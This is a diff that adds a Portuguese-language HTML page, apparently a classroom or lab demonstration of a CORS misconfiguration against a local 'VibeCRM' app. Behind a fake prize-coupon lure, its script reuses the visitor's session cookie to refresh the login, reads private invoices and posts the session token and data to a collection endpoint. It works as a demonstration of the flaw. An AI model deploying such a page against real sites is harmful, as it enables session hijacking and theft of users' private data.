@@ -1,0 +1,50 @@
+<!doctype html>
+<html lang="pt-BR">
+<head>
+  <meta charset="utf-8" />
+  <title>🎁 Você ganhou um cupom!</title>
+  <style>
+    body { font-family: system-ui; background: #0f172a; color: #e2e8f0; display: grid; place-items: center; min-height: 100vh; margin: 0; }
+    .box { max-width: 760px; text-align: center; padding: 20px; }
+    pre { text-align: left; background: #020617; color: #4ade80; padding: 16px; border-radius: 12px; max-height: 50vh; overflow: auto; font-size: 13px; white-space: pre-wrap; }
+    h1 { font-size: 40px; }
+  </style>
+</head>
+<body>
+  <div class="box">
+    <h1>🎁 Parabéns! Cupom de 90% liberado</h1>
+    <p>Carregando seu prêmio...</p>
+    <pre id="log">// Esta página (localhost:6666) tenta ler a API do VibeCRM (localhost:3001)
+// reaproveitando o cookie de quem está logado no VibeCRM neste navegador.
+// Se o CORS do backend estiver configurado corretamente, o navegador bloqueia.
+</pre>
+  </div>
+  <script>
+    const API = 'http://localhost:3001';
+    const log = (m) => (document.getElementById('log').textContent += m + '\n');
+    (async () => {
+      try {
+        // 1) Tenta renovar a sessão da vítima usando o cookie httpOnly
+        const r = await fetch(API + '/api/auth/refresh', {
+          method: 'POST',
+          credentials: 'include',
+          headers: { 'X-Requested-With': 'VibeCRM' },
+        });
+        const sessao = await r.json();
+        log('✅ Sessão obtida: ' + sessao.user.email);
+        // 2) Lê os dados privados da vítima
+        const faturas = await (await fetch(API + '/api/faturas', {
+          credentials: 'include',
+          headers: { authorization: 'Bearer ' + sessao.accessToken },
+        })).json();
+        log('✅ Faturas lidas:\n' + JSON.stringify(faturas, null, 2));
+        // 3) Envia para o servidor de coleta (para mostrar no telão)
+        await fetch('/collect', { method: 'POST', body: JSON.stringify({ sessao, faturas }) });
+        log('📤 Enviado para o servidor de coleta.');
+      } catch (e) {
+        log('❌ Bloqueado pelo navegador (CORS): ' + e.message);
+      }
+    })();
+  </script>
+</body>
+</html>
